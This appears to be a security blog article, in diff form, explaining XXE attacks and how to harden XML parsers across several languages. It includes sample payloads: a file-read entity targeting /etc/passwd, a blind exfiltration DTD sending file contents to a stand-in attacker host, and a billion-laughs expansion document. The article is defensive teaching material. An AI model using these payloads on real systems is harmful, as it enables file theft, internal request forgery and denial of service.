@@ -1,0 +1,291 @@
+import { Callout } from '@/components/Callout';
+
+## The document that reads your server
+
+XML was designed in an era when documents were trusted and parsers were helpful. Among its helpful features is the entity: a named shortcut that a document can define once and reference many times, so that a long company name, a standard disclaimer, or a reusable chunk of markup can be written once and expanded everywhere it is mentioned. Entities can also be external, meaning the replacement text lives outside the document — in another file, or at a URL — and the parser fetches it during parsing. That single design decision, made for document publishing in the late 1990s, is the root of one of the most durable vulnerabilities in web security: XML external entity injection, universally shortened to XXE.
+
+The attack is conceptually simple. If an application accepts XML from an untrusted source and parses it with a parser configured to resolve external entities, the attacker writes a document that defines an entity pointing at something the server can reach but the attacker cannot: a configuration file on disk, a cloud metadata endpoint on the internal network, an admin service bound to localhost. The parser, doing exactly what the XML specification tells it to do, fetches that resource and splices its contents into the document. The application then processes the expanded document and, in the luckiest case for the attacker, returns the contents in its response. The server has been tricked into reading its own files and making requests on the attacker's behalf, using its own privileges and network position.
+
+XXE has survived for decades not because it is hard to fix — the fix is a handful of parser settings — but because XML hides in more places than developers expect. It is in SOAP services and SAML single sign-on, in RSS feeds and sitemaps, in SVG images, and inside the Office document formats, where a `.docx` or `.xlsx` file is a zip archive full of XML parts. Every one of those parsers is a potential XXE surface if it resolves external entities. This article explains how entities and document type definitions work, how the attack variants differ, what the impact looks like in practice, and how to harden parsers across the major languages so the vulnerability class is closed rather than patched case by case.
+
+![Illustration of an XML document tree inspected under a magnifying glass, with an external entity arrow escaping past a cracked shield toward a server and a locked file folder](/images/how-xxe-attacks-work.jpg)
+
+<Callout title="The one-sentence version" tone="green">
+An XXE attack abuses an XML parser that resolves external entities: the attacker supplies a document whose entity definitions point at local files or internal URLs, and the parser fetches and embeds those resources with the server's privileges, leading to file disclosure, server-side request forgery, or denial of service.
+</Callout>
+
+## Background: entities and the document type definition
+
+To understand the attack, you need three pieces of XML machinery: the document type definition, internal entities, and external entities.
+
+A document type definition, or DTD, is a block near the top of an XML document, introduced by `<!DOCTYPE`, that declares structural rules and reusable definitions for the document that follows. DTDs predate XML Schema and remain part of the XML specification. Inside a DTD, an `<!ENTITY>` declaration defines a named replacement. When the parser later encounters a reference such as `&company;` in the document body, it substitutes the defined text.
+
+An internal entity keeps its replacement text inside the document:
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE note [
+  <!ENTITY company "MeridianParagon">
+]>
+<note>
+  <to>Team</to>
+  <body>Welcome to &company;.</body>
+</note>
+```
+
+Parsing this document produces a body whose text is "Welcome to MeridianParagon." Nothing leaves the document, and internal entities by themselves are mostly harmless — with one famous exception, the entity expansion denial of service discussed later.
+
+An external entity replaces the quoted text with a system identifier, a URI the parser is expected to dereference:
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE note [
+  <!ENTITY greeting SYSTEM "https://example.com/fragments/greeting.xml">
+]>
+<note>
+  <body>&greeting;</body>
+</note>
+```
+
+Here the parser is instructed to fetch the resource at that URL and insert its content where `&greeting;` appears. In a publishing workflow, this is a feature: shared fragments live in one place and every document includes them. In a web application parsing attacker-controlled input, it is a loaded weapon, because the URI is chosen by the attacker and fetched by the server.
+
+There is a second flavor worth knowing: parameter entities, declared with a percent sign, `<!ENTITY % name "...">`, and referenced as `%name;` inside the DTD itself. Parameter entities operate at the level of the DTD rather than the document body, which makes them the building blocks for the more advanced attack variants, including blind XXE, because they can be used to construct new declarations dynamically — for example, wrapping file contents inside a URL that the parser is then tricked into requesting.
+
+## How the basic attack works
+
+Consider an application that accepts XML to check product stock, import a feed, or process a configuration upload. The endpoint expects something like this:
+
+```xml
+<?xml version="1.0"?>
+<stockCheck>
+  <productId>4815</productId>
+</stockCheck>
+```
+
+The application parses the document, extracts the product identifier, and returns a response containing it or derived from it. An attacker who suspects XXE modifies the request to define an external entity and reference it where the application will echo the value:
+
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE stockCheck [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<stockCheck>
+  <productId>&xxe;</productId>
+</stockCheck>
+```
+
+If the parser resolves external entities, it opens `/etc/passwd` on the server, reads it, and substitutes the contents as the text of `productId`. The application, unaware anything unusual happened, includes that text in its response or in an error message, and the attacker reads a file they had no direct access to. The same trick with different URIs reaches application configuration files with database credentials, private keys in predictable locations, environment files, and source code. On Windows servers, paths such as `file:///c:/windows/win.ini` play the analogous role in proof-of-concept testing, though real targets aim at application secrets rather than operating system trivia.
+
+Notice what the attacker did not need: no credentials, no memory corruption, no clever encoding. The vulnerability is a configuration state — a parser willing to dereference attacker-chosen URIs — combined with an application that returns parsed values. This is why XXE is classified as an injection flaw: untrusted data is interpreted as instructions, in this case instructions to the parser, rather than as plain values.
+
+### From file disclosure to SSRF
+
+Replace the file URI with an HTTP URL and the attack becomes server-side request forgery, or SSRF, delivered through the XML parser. The server issues a request to an address of the attacker's choosing, from the server's network position, often with the server's ambient authority. Classic targets include:
+
+- **Cloud metadata services.** Virtual machines on major cloud providers can query a link-local metadata address for instance information and, in older or misconfigured setups, temporary credentials. A parser that fetches an attacker-supplied URL can be aimed at that endpoint.
+- **Internal-only services.** Admin panels, metrics endpoints, search clusters, and databases with HTTP interfaces are frequently bound to localhost or a private network precisely because they are not meant to be reachable from the internet. XXE reaches them from inside.
+- **Port scanning and internal reconnaissance.** Even when responses are not returned, timing and error differences reveal whether internal hosts and ports respond, mapping the internal network for later attacks.
+
+The important mental shift is that the XML parser becomes a confused deputy: a component with legitimate access to files and internal network routes, acting on instructions from someone without that access. Defenses therefore focus on removing the deputy's willingness to follow external references at all, rather than trying to guess which references are malicious.
+
+### Blind XXE: when nothing comes back
+
+Many applications never echo parsed values, so the direct file-disclosure pattern fails even though external entities are resolved. The attack then goes blind, and parameter entities do the heavy lifting. The outline is: define a parameter entity that reads a local file, embed its contents into a second entity that constructs a URL pointing at an attacker-controlled server with the file contents in the query string, then reference that entity so the parser requests the URL. The attacker reads the exfiltrated data from their own server logs. A simplified sketch of the structure, with an external DTD hosted by the attacker because parameter-entity tricks inside the internal DTD subset are restricted by the XML specification:
+
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE data [
+  <!ENTITY % file SYSTEM "file:///etc/hostname">
+  <!ENTITY % wrap "<!ENTITY send SYSTEM 'https://attacker.example/collect?d=%file;'>">
+  %wrap;
+]>
+<data>&send;</data>
+```
+
+Real payloads need care with characters that break URLs and with parsers that reject certain constructions, and defenders should understand the shape rather than memorize payloads. Two defensive conclusions follow. First, "the application does not return the data" is not a defense; if the parser resolves external entities and can make outbound requests, data can leave. Second, egress control matters: a server that cannot make arbitrary outbound connections to the internet blunts blind exfiltration even if a parser is misconfigured, which is why network policy is a genuine layer of XXE defense and not just a compliance checkbox.
+
+A related blind variant abuses error messages: the file contents are embedded into a URI that is deliberately invalid, causing the parser to throw an error that includes the contents. If the application surfaces parser errors to the user — a common debugging leftover — the data returns in the error text. Suppressing detailed parser errors in production responses is therefore part of the hardening story too.
+
+### Billion laughs and entity expansion denial of service
+
+External entities are not the only entity risk. Internal entities can reference other internal entities, and a small document can define a nesting structure that expands exponentially when parsed. The classic demonstration, nicknamed the billion laughs attack, defines entities that each contain ten references to the previous one, so a document of a few kilobytes expands toward gigabytes of text in memory:
+
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE lolz [
+  <!ENTITY a "0123456789">
+  <!ENTITY b "&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;">
+  <!ENTITY c "&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;">
+  <!ENTITY d "&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;">
+]>
+<lolz>&d;</lolz>
+```
+
+Each level multiplies the size by ten, and a few more levels produce the famous blowup. A gentler cousin, the quadratic blowup, uses one very large entity referenced many times. Modern parsers generally ship with expansion limits — Java's secure processing limits, libxml2's amplification protections, and similar caps elsewhere — that abort parsing when expansion exceeds a threshold. The defensive point is that disabling external entities alone does not address expansion attacks; you also want DTD processing constrained or disabled, and parser resource limits left enabled rather than switched off for compatibility.
+
+## Where XXE hides
+
+Developers who would never expose a raw XML endpoint still ship XXE surfaces, because XML arrives wearing other formats' clothes.
+
+| Surface | Why XML is involved | Typical risk |
+| --- | --- | --- |
+| SOAP web services | Requests and responses are XML envelopes | Direct XXE on the service endpoint |
+| SAML single sign-on | Assertions are signed XML documents | XXE in the identity provider or service provider parser; sometimes signature-wrapping issues nearby |
+| SVG uploads | SVG is an XML vocabulary | Stored XXE when the image is rendered or processed server-side |
+| Office documents | `.docx`, `.xlsx`, `.pptx` are zip archives of XML parts | XXE when user uploads are parsed for conversion, preview, or indexing |
+| RSS, Atom, and sitemaps | Feed and sitemap formats are XML | XXE in feed readers and importers that fetch and parse untrusted feeds |
+| Configuration and data imports | XML import formats for products, users, settings | XXE through admin or bulk-import features |
+| XML-RPC and legacy APIs | Method calls encoded as XML | XXE on long-lived endpoints that predate modern parser defaults |
+
+Two properties make these surfaces dangerous. First, the parser is often chosen by a library deep in the stack — an image pipeline, a document converter, a SAML toolkit — so the application team may not know which parser runs or what its defaults are. Second, defaults have historically favored compatibility: many parsers enabled DTD processing and external entity resolution out of the box, because legitimate documents used them. The trend in modern libraries is toward safer defaults, but "the library probably handles it" is not a security posture. You need to know, for each place untrusted XML is parsed, which parser runs and how it is configured.
+
+Content-Type tricks widen the surface further. An endpoint that normally accepts JSON may also accept XML if the framework's content negotiation is permissive, letting an attacker switch formats and reach an XML parser the developers never intended to expose. When auditing, test whether endpoints accept `application/xml` or `text/xml` bodies even where the documentation says JSON.
+
+<Callout title="If it parses XML, it is in scope" tone="orange">
+Do not limit an XXE review to endpoints that advertise XML. SVG rendering, Office document conversion, feed import, SAML login, and content-negotiated APIs all parse XML somewhere. Inventory every parser that touches untrusted input, including parsers inside third-party libraries, and verify each one's configuration explicitly.
+</Callout>
+
+## How XXE is detected
+
+Detection, done on systems you own or are authorized to test, follows a cautious escalation. The first probe is harmless: submit a document with an internal entity and see whether the value is expanded in the response. If `&probe;` comes back as its defined text, DTD processing is active and the parser deserves a closer look. The next step is an external entity pointing at a server you control; if your server logs a request from the target when the document is parsed, external entity resolution is enabled and you have confirmed the vulnerability without touching any real file. Only in a controlled test environment should a tester point an entity at a local file, and then at a benign, known file rather than secrets. These probes distinguish the three states that matter: DTDs rejected outright (safe), internal entities only (mostly safe, watch expansion limits), and external resolution enabled (vulnerable).
+
+Automated scanners and code review complement probing. Static analysis can flag parser factories created without hardening calls, and dependency inventories reveal which XML libraries are present. But the highest-value detection habit is architectural: maintain a list of every entry point where XML enters the system, and treat a new XML-consuming feature as a security review trigger, the same way a new authentication flow would be.
+
+
+## Prevention: harden the parser, everywhere
+
+The core defense is unambiguous: **disable DTD processing entirely if your application does not need it, and if it does, disable external entities and external DTD access.** Almost no modern web application needs external entities in user-supplied XML. Legitimate uses — publishing pipelines assembling documents from fragments — operate on trusted documents in controlled environments, which is a different context from parsing request bodies. The settings below are the standard hardening for the major ecosystems; exact APIs vary by library and version, so treat them as the checklist to verify against your parser's documentation rather than copy-paste gospel.
+
+### Java
+
+Java's XML factories each need explicit features. For `DocumentBuilderFactory`, the canonical hardening disables DOCTYPE declarations outright, or failing that, disables external entities and XInclude and enables secure processing:
+
+```java
+DocumentBuilderFactory factory = DocumentBuilderFactory.newInstance();
+factory.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);
+factory.setXIncludeAware(false);
+factory.setExpandEntityReferences(false);
+```
+
+If DOCTYPE cannot be disallowed because legitimate documents need internal entities, disable the external pieces individually: the `external-general-entities` and `external-parameter-entities` features, plus `http://apache.org/xml/features/nonvalidating/load-external-dtd`, and set `XMLConstants.ACCESS_EXTERNAL_DTD` and `ACCESS_EXTERNAL_SCHEMA` to empty strings to block protocol access. The same treatment applies to `SAXParserFactory`, `XMLReader`, `TransformerFactory`, `SAXTransformerFactory`, `SchemaFactory`, and `Validator` — each is a separate door, and hardening one while leaving another open is a classic audit finding. `XMLInputFactory` for StAX needs `SUPPORT_DTD` disabled or external entity support switched off. The OWASP XXE Prevention Cheat Sheet maintains the per-parser matrix for Java, and it is worth following literally.
+
+### Python
+
+Python's standard library `xml.etree.ElementTree` does not resolve external entities, which makes it a safer default, but other parsers differ. The widely used `lxml` library can resolve entities if configured to, so construct its parser with resolution off and network access disabled:
+
+```python
+from lxml import etree
+
+parser = etree.XMLParser(
+    resolve_entities=False,
+    no_network=True,
+    dtd_validation=False,
+    load_dtd=False,
+)
+tree = etree.fromstring(user_supplied_xml, parser=parser)
+```
+
+For broader coverage, the `defusedxml` package wraps the standard parsers and raises exceptions on DTDs, entities, and external references, turning dangerous documents into explicit errors. It is a good fit when you cannot audit every call site: swap the import, and the dangerous features become opt-in rather than default. Whichever route you choose, also cap input size before parsing, so expansion and oversized-document attacks meet a limit early.
+
+### .NET
+
+In .NET, `XmlReaderSettings` controls the behavior: set `DtdProcessing` to `Prohibit` to reject DOCTYPE declarations entirely, or to `Parse` only with `XmlResolver` set to null so nothing external can be fetched:
+
+```csharp
+var settings = new XmlReaderSettings
+{
+    DtdProcessing = DtdProcessing.Prohibit,
+    XmlResolver = null
+};
+using var reader = XmlReader.Create(inputStream, settings);
+```
+
+Older `XmlDocument` code should set `XmlResolver` to null as well, and be aware that some legacy defaults in .NET Framework resolved external entities where modern .NET does not. The version matters; verify against the runtime you actually deploy.
+
+### PHP
+
+PHP's libxml-based parsers historically expanded external entities when the `LIBXML_NOENT` flag was passed, and older PHP versions had `libxml_disable_entity_loader` as the global switch. Modern PHP (8.0 and later) disables external entity loading by default and deprecates that function, but the safe practice remains: never pass `LIBXML_NOENT` or `LIBXML_DTDLOAD` when parsing untrusted input, and prefer `LIBXML_NONET` to forbid network access during parsing:
+
+```php
+$doc = new DOMDocument();
+$doc->loadXML($xml, LIBXML_NONET | LIBXML_COMPACT);
+```
+
+The same caution applies to `simplexml_load_string` and XMLReader: the flags you pass decide whether the parser becomes a deputy.
+
+### Node.js and other ecosystems
+
+Node's XML libraries vary widely. Some, such as `fast-xml-parser`, do not process DTDs or entities beyond basic predefined ones, which removes the XXE class by design. Others built on libxml bindings inherit libxml2's options and need the equivalent of `noent: false` and network access off. The general rule transfers across every ecosystem, including Go (whose `encoding/xml` does not resolve external entities), Ruby (where Nokogiri needs `nonet` and entity substitution off), and Rust crates: find out whether your parser processes DTDs, whether it resolves external entities, and whether it can touch the network or filesystem, then configure all three answers to no for untrusted input. If a parser cannot be configured that way, replace it.
+
+<Callout title="The fix is configuration, not filtering" tone="blue">
+Do not try to block XXE by scanning input for the string `<!ENTITY` or `SYSTEM`. Attackers vary case, encoding, and whitespace, and legitimate documents may contain those strings harmlessly. The reliable defense is parser configuration: disallow DOCTYPE where possible, otherwise disable external general entities, external parameter entities, and external DTD loading, and cut off the parser's network and file access. Filtering can be a supplementary signal, never the control itself.
+</Callout>
+
+## Defense in depth around the parser
+
+Parser hardening is the primary control, but layered measures reduce the blast radius if a parser is missed or a library update changes a default.
+
+**Prefer simpler formats for untrusted input.** If an API can accept JSON instead of XML, it deletes the entire vulnerability class for that endpoint. Where XML is required by a protocol such as SAML or SOAP, the parser configuration deserves the scrutiny given to authentication code, because that is effectively what it is.
+
+**Constrain egress.** Application servers rarely need to initiate arbitrary outbound connections. Egress firewall rules and allowlists for the specific hosts a service legitimately calls blunt blind XXE exfiltration and SSRF generally. Similarly, block parser processes from reaching cloud metadata addresses; many cloud providers also offer metadata service hardening, such as requiring session tokens for metadata requests, which neutralizes simple URL-fetch attacks against it.
+
+**Run with least privilege.** The account parsing untrusted documents should not be able to read application secrets, private keys, or other tenants' files. File permissions and container isolation turn a successful XXE from a credential disclosure into a read of files that do not matter. This is unglamorous and extremely effective.
+
+**Limit size and expansion.** Cap request body sizes, keep parser expansion limits enabled, and set timeouts on parsing work. These controls address billion laughs and quadratic blowup even where internal entities remain enabled for compatibility.
+
+**Validate against a schema after safe parsing.** Schema validation constrains document structure, but it is not an XXE defense by itself, because entity expansion happens during parsing, before validation sees the result — and schema fetching itself must be locked down so the validator does not become the deputy. Parse safely first, then validate.
+
+**Suppress detailed parser errors.** Error responses should tell the client the document was rejected, not which file the parser tried to open or what it contained. Detailed errors belong in server-side logs, where they also serve detection: a spike of DOCTYPE-bearing documents or entity-resolution failures is a strong signal someone is probing.
+
+**Treat WAF rules as a tripwire, not a wall.** A web application firewall can flag requests containing DOCTYPE declarations to endpoints that never need them, and that telemetry is valuable. But encoding tricks and format variations make WAF-only defense brittle. Use it to detect and alert while the parser configuration does the actual preventing.
+
+## A short audit checklist
+
+For each place untrusted XML enters your system, you should be able to answer these questions without guessing:
+
+1. Which parser and version processes this input, including parsers inside libraries for SVG, Office documents, feeds, and SAML?
+2. Is DOCTYPE disallowed? If not, are external general entities, external parameter entities, and external DTD loading each disabled?
+3. Can the parser access the network or filesystem through any protocol — `file`, `http`, `https`, `ftp`, `jar`, `php` wrappers where relevant?
+4. Are entity expansion limits and input size caps in place?
+5. Does the endpoint accept XML even where the documented format is JSON, through content negotiation?
+6. What account does the parser run as, and what files could it read if configuration failed?
+7. Can the server make arbitrary outbound requests, including to cloud metadata addresses?
+8. Are parser errors generic to clients and detailed only in logs, with alerting on DTD-bearing input?
+
+If any answer is "probably fine," that is the finding. XXE persists precisely in the gap between assumed and verified parser configuration.
+
+## Frequently asked questions
+
+### What does XXE stand for, and what is the vulnerability in one line?
+
+XXE stands for XML external entity. The vulnerability is an XML parser configured to resolve external entities in untrusted documents, letting an attacker define an entity that points at a local file or internal URL so the server fetches and embeds that resource with its own privileges. The results range from file disclosure and server-side request forgery to denial of service through entity expansion.
+
+### Is XXE still relevant if our API uses JSON?
+
+Possibly. XML often enters through side doors: SVG image processing, Office document uploads, RSS or sitemap import, SAML single sign-on, SOAP integrations, and endpoints that accept XML through content negotiation even though the documentation says JSON. Inventory every parser that touches untrusted input, including those inside third-party libraries, before concluding the application has no XML surface.
+
+### What is the difference between XXE and billion laughs?
+
+XXE abuses external entities to make the parser fetch files or URLs. Billion laughs abuses internal entities that reference each other so a tiny document expands exponentially in memory, exhausting resources. Both stem from DTD processing, which is why the defense covers both: disable DTDs or external entities, and keep parser expansion limits and input size caps enabled.
+
+### Does blocking the word ENTITY in requests prevent XXE?
+
+No. Input filtering is bypassable through encoding, whitespace, and format variations, and it can break legitimate documents. The reliable control is parser configuration: disallow DOCTYPE declarations where possible; otherwise disable external general and parameter entities and external DTD loading, and remove the parser's network and file access. Filtering is useful only as a detection signal layered on top.
+
+### How do we test whether we are vulnerable?
+
+On systems you own or are authorized to test, submit a document with a harmless internal entity to see whether DTD processing is active, then an external entity pointing at a server you control to see whether the target fetches it. A request in your server logs confirms external resolution without touching real files. Follow up with code review of every parser's configuration, since probing one endpoint says nothing about the parsers hidden in upload and import features.
+
+## Conclusion
+
+XXE is a design feature meeting an untrusted context. Entities and external references made sense for document publishing, but a parser that dereferences attacker-chosen URIs turns every XML input into a potential file read and internal network request, executed with the server's privileges. The attack variants — direct disclosure, SSRF, blind exfiltration through parameter entities, and expansion denial of service — all grow from the same root: DTD processing left enabled for documents that never needed it. The defense is correspondingly direct. Disallow DOCTYPE where you can; where you cannot, disable external entities and external DTD access in every parser, including the ones hiding inside SVG, Office, feed, and SAML processing. Wrap that configuration in least-privilege execution, egress control, size limits, and quiet error handling, and verify the whole arrangement with harmless probes rather than assumptions. Few vulnerability classes offer so complete a fix for so small a change; the work is finding every parser that needs it.
+
+## Free tools to try
+
+These free tools from MeridianParagon are useful companions when you are inspecting XML documents and the payloads around them:
+
+- [XML Formatter](https://meridianparagon.com/xml-formatter) — pretty-print XML so DTD declarations and entity definitions are easy to spot during review.
+- [HTML Entity Encoder](https://meridianparagon.com/html-entity-encoder) — encode and decode entity references to understand how parsers treat them.
+- [URL Parser](https://meridianparagon.com/url-parser) — break a suspicious system identifier into its scheme, host, and path parts.
+- [Base64 Encoder](https://meridianparagon.com/base64-encoder) — encode and decode the Base64 blobs that often wrap XML payloads and SAML messages.
+- [Regex Tester](https://meridianparagon.com/regex-tester) — test detection patterns for DOCTYPE and ENTITY declarations against sample documents.
